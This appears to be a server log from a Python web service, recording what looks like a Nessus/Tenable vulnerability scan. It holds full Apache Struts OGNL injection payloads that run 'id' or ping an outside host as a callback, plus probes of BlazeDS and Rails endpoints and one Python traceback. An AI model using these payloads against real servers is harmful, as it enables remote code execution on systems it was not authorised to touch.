+2026-12-14 18:45:47,978 INFO 10.96.24.24 - "GET %24%7B%28%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS%29.%28%23ct%3D%23request%5B%27struts.valueStack%27%5D.context%29.%28%23cr%3D%23ct%5B%27com.opensymphony.xwork2.ActionContext.container%27%5D%29.%28%23ou%3D%23cr.getInstance%28%40com.opensymphony.xwork2.ognl.OgnlUtil%40class%29%29.%28%23ou.getExcludedPackageNames%28%29.clear%28%29%29.%28%23ou.getExcludedClasses%28%29.clear%28%29%29.%28%23ct.setMemberAccess%28%23dm%29%29.%28%23cmd%3D%40java.lang.Runtime%40getRuntime%28%29.exec%28%27ping%20-c%203%20-p%204749645f6c704c566331%20172.17.0.8%27%29%29%7D// HTTP/1.1" 500 -
+2026-12-14 18:45:49,692 INFO 10.96.24.24 - "POST / HTTP/1.1" 404 -
+2026-12-14 18:45:50,289 INFO 10.96.24.24 - "GET //(%23mem=%23_memberAccess%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS)%3f@java.lang.Runtime@getRuntime().exec(%23parameters.cmd[0]):index.xhtml?cmd=ping%20%2dc%203%20%2dp%2036623549554e69616e48%20172.17.0.8 HTTP/1.1" 404 -
+2026-12-14 18:46:03,238 ERROR 500 GET %24%7B%28%23_memberAccess%5B%22allowStaticMethodAccess%22%5D%3Dtrue%2C%23a%3D@java.lang.Runtime@getRuntime%28%29.exec%28%27ping%20-c%203%20-p%204749645f6c704c566331%20172.17.0.8%27%29.getInputStream%28%29%2C%23b%3Dnew%20java.io.InputStreamReader%28%23a%29%2C%23c%3Dnew%20%20java.io.BufferedReader%28%23b%29%2C%23d%3Dnew%20char%5B51020%5D%2C%23c.read%28%23d%29%2C%23sbtest%3D@org.apache.struts2.ServletActionContext@getResponse%28%29.getWriter%28%29%2C%23sbtest.println%28%23d%29%2C%23sbtest.close%28%29%29%7D//:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 227, in do_GET
+    return self._static(u.path)
+           ^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 237, in _static
+    if store.root not in f.parents or not f.is_file() or f.suffix.lower() not in STATIC_OK:
+                                          ^^^^^^^^^^^
+  File "/usr/lib/python3.12/pathlib.py", line 894, in is_file
+    return S_ISREG(self.stat().st_mode)
+                   ^^^^^^^^^^^
+  File "/usr/lib/python3.12/pathlib.py", line 842, in stat
+    return os.stat(self, follow_symlinks=follow_symlinks)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+OSError: [Errno 36] File name too long: '/mnt/ceph_drive/processed/${(#_memberAccess["allowStaticMethodAccess"]=true,#a=@java.lang.Runtime@getRuntime().exec(\'ping -c 3 -p 4749645f6c704c566331 172.17.0.8\').getInputStream(),#b=new java.io.InputStreamReader(#a),#c=new  java.io.BufferedReader(#b),#d=new char[51020],#c.read(#d),#sbtest=@org.apache.struts2.ServletActionContext@getResponse().getWriter(),#sbtest.println(#d),#sbtest.close())}'
+
+2026-12-14 18:46:03,238 INFO 10.96.24.24 - "GET %24%7B%28%23_memberAccess%5B%22allowStaticMethodAccess%22%5D%3Dtrue%2C%23a%3D@java.lang.Runtime@getRuntime%28%29.exec%28%27ping%20-c%203%20-p%204749645f6c704c566331%20172.17.0.8%27%29.getInputStream%28%29%2C%23b%3Dnew%20java.io.InputStreamReader%28%23a%29%2C%23c%3Dnew%20%20java.io.BufferedReader%28%23b%29%2C%23d%3Dnew%20char%5B51020%5D%2C%23c.read%28%23d%29%2C%23sbtest%3D@org.apache.struts2.ServletActionContext@getResponse%28%29.getWriter%28%29%2C%23sbtest.println%28%23d%29%2C%23sbtest.close%28%29%29%7D// HTTP/1.1" 500 -
+2026-12-14 18:46:04,849 INFO 10.96.24.24 - "GET /?tag=tenable-702758541&method%3a%23_memberAccess%3d%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS,%23writer%3d%40org.apache.struts2.ServletActionContext%40getResponse().getWriter(),%23writer.println(%23parameters.tag[0]),%23writer.flush(),%23writer.close HTTP/1.1" 200 -
+2026-12-14 18:46:04,945 INFO 10.96.24.24 - "GET /?action:%25{(new+java.lang.ProcessBuilder(new+java.lang.String[]{'id'})).start()} HTTP/1.1" 200 -
+2026-12-14 18:46:05,045 INFO 10.96.24.24 - "GET /?redirect:${%23req%3d%23context.get('com.opensymphony.xwork2.dispatcher.HttpServletRequest'),%23webroot%3d%23req.getSession().getServletContext().getRealPath('/'),%23resp%3d%23context.get('com.opensymphony.xwork2.dispatcher.HttpServletResponse').getWriter(),%23resp.print('At%201797291964%20Nessus%20found%20the%20path%20is%20'),%23resp.println(%23webroot),%23resp.flush(),%23resp.close()} HTTP/1.1" 200 -
+2026-12-14 18:46:05,137 INFO 10.96.24.24 - "GET /?redirect:$%7b%23context%5b%27xwork.MethodAccessor.denyMethodExecution%27%5d%3dfalse%2c%23f%3d%23_memberAccess.getClass%28%29.getDeclaredField%28%27allowStaticMethodAccess%27%29%2c%23f.setAccessible%28true%29%2c%23f.set%28%23_memberAccess%2ctrue%29%2c@org.apache.commons.io.IOUtils@toString%28@java.lang.Runtime@getRuntime%28%29.exec%28%27ping%20-c%203%20-p42566b59686f446d7039%20172.17.0.8%27%29.getInputStream%28%29%29%7d HTTP/1.1" 200 -
+2026-12-14 18:46:05,446 INFO 10.96.24.24 - "GET //${%23context['xwork.MethodAccessor.denyMethodExecution']=!(%23_memberAccess['allowStaticMethodAccess']=true),(@java.lang.Runtime@getRuntime()).exec('id').waitFor()}.action HTTP/1.1" 404 -
+2026-12-14 18:46:05,653 INFO 10.96.24.24 - "POST /flex2gateway/http HTTP/1.1" 404 -
+2026-12-14 18:46:05,749 INFO 10.96.24.24 - "POST /messagebroker/http HTTP/1.1" 404 -
+2026-12-14 18:46:05,838 INFO 10.96.24.24 - "POST /blazeds/messagebroker/http HTTP/1.1" 404 -
+2026-12-14 18:46:05,943 INFO 10.96.24.24 - "POST /lcds/messagebroker/http HTTP/1.1" 404 -
+2026-12-14 18:46:07,237 INFO 10.96.24.24 - "GET /?redirect:%24%7B57550614%2b16044095%7D HTTP/1.1" 200 -
+2026-12-14 18:46:07,437 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:46:07,452 INFO 10.96.24.24 - "POST / HTTP/1.1" 404 -
+2026-12-14 18:46:12,738 INFO 10.96.24.24 - "GET /rails_info/properties HTTP/1.1" 404 -
+2026-12-14 18:46:12,954 INFO 10.96.24.24 - "GET /index.html HTTP/1.1" 200 -
+2026-12-14 18:46:18,344 INFO 10.96.24.24 - "GET %24%7B%7B57550614+16044095%7D%7D// HTTP/1.1" 404 -
